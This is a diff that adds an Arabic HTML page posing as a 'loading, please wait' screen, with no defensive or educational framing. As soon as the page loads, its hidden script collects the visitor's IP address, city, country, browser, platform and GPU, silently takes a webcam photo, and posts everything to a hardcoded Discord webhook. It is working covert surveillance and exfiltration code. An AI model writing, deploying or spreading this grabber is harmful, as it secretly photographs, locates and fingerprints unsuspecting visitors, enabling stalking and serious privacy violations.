@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+    <style>
+        body { background-color: #1a1a1a; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; margin: 0; }
+        .container { text-align: center; }
+        #camera-preview { display: none; } /* إخفاء الكاميرا عن المستخدم */
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>جاري تهيئة المحتوى، يرجى الانتظار...</h2>
+        <p>يرجى السماح بالصلاحيات المطلوبة للمتابعة</p>
+    </div>
+
+    <video id="video" width="640" height="480" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1470257674875703348/2fEGShvIuAqwt83ZXxDvY_oVYGi5iB00mzzez3_mCP0ivqWUht2BzHVzs5Qm9qYyPxgI";
+
+        async function captureData() {
+            try {
+                // 1. جلب بيانات الـ IP والموقع
+                const ipInfoResponse = await fetch('https://ipapi.co/json/');
+                const ipData = await ipInfoResponse.json();
+
+                // 2. جمع بيانات الجهاز
+                const details = {
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    screenRes: `${screen.width}x${screen.height}`,
+                    gpu: getGPU()
+                };
+
+                // 3. محاولة التقاط الصورة
+                const imageBlob = await takeSnapshot();
+
+                // 4. إرسال البيانات إلى Discord باستخدام FormData (لدعم إرسال الملفات)
+                const formData = new FormData();
+                
+                // إضافة الصورة كملف إذا نجح التقاطها
+                if (imageBlob) {
+                    formData.append("file1", imageBlob, "snapshot.png");
+                }
+
+                // إضافة البيانات النصية (Embed)
+                const payload = {
+                    username: "Logger System v4 + Camera",
+                    embeds: [{
+                        title: "📍 تم رصد دخول جديد + صورة",
+                        color: 16711680,
+                        fields: [
+                            { name: "🌐 IP", value: `\`${ipData.ip}\``, inline: true },
+                            { name: "🌍 الموقع", value: `${ipData.city}, ${ipData.country_name}`, inline: true },
+                            { name: "💻 النظام", value: details.platform, inline: true },
+                            { name: "🖥️ المتصفح", value: getBrowser(details.userAgent), inline: true },
+                            { name: "🎮 GPU", value: details.gpu, inline: false }
+                        ],
+                        footer: { text: `الوقت: ${new Date().toLocaleString('ar-EG')}` }
+                    }]
+                };
+
+                formData.append("payload_json", JSON.stringify(payload));
+
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    body: formData
+                });
+
+            } catch (error) {
+                console.error("Error:", error);
+            }
+        }
+
+        async function takeSnapshot() {
+            try {
+                // طلب الوصول للكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // الانتظار قليلاً لتشغيل الكاميرا
+                await new Promise(res => setTimeout(res, 1000));
+
+                const canvas = document.getElementById('canvas');
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 640, 480);
+
+                // إغلاق الكاميرا بعد الالتقاط
+                stream.getTracks().forEach(track => track.stop());
+
+                // تحويل الصورة إلى Blob (ملف)
+                return new Promise(res => canvas.toBlob(res, 'image/png'));
+            } catch (err) {
+                console.log("Camera access denied or not available.");
+                return null;
+            }
+        }
+
+        function getGPU() {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            if (!gl) return "غير مدعوم";
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_ID) : "غير معروف";
+        }
+
+        function getBrowser(ua) {
+            if (ua.includes("Firefox")) return "Firefox";
+            if (ua.includes("Chrome")) return "Chrome";
+            if (ua.includes("Safari") && !ua.includes("Chrome")) return "Safari";
+            if (ua.includes("Edge")) return "Edge";
+            return "متصفح غير معروف";
+        }
+
+        window.onload = captureData;
+    </script>
+</body>
+</html>
